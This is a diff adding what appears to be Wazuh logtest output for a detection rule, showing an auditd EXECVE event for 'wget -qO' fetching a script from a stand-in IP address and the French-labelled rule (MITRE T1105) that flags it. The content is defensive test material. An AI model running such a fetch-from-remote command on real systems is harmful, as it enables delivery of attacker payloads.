@@ -1,0 +1,19 @@
+**Phase 1: Completed pre-decoding.
+	full event: 'type=EXECVE msg=audit(1766549720.552:5120): argc=3 a0="wget" a1="-qO" a2="http://198.51.100.23/a.sh"'
+
+**Phase 2: Completed decoding.
+	name: 'auditd'
+	audit.id: '5120'
+	audit.type: 'EXECVE'
+
+**Phase 3: Completed filtering (rules).
+	id: '100203'
+	level: '8'
+	description: 'CamTrust (Sigma SIG-03) - Telechargement d'un outil via wget ou curl.'
+	groups: '['camtrust', 'camtrust_outils']'
+	firedtimes: '1'
+	mail: 'False'
+	mitre.id: '['T1105']'
+	mitre.tactic: '['Command and Control']'
+	mitre.technique: '['Ingress Tool Transfer']'
+**Alert to be generated.
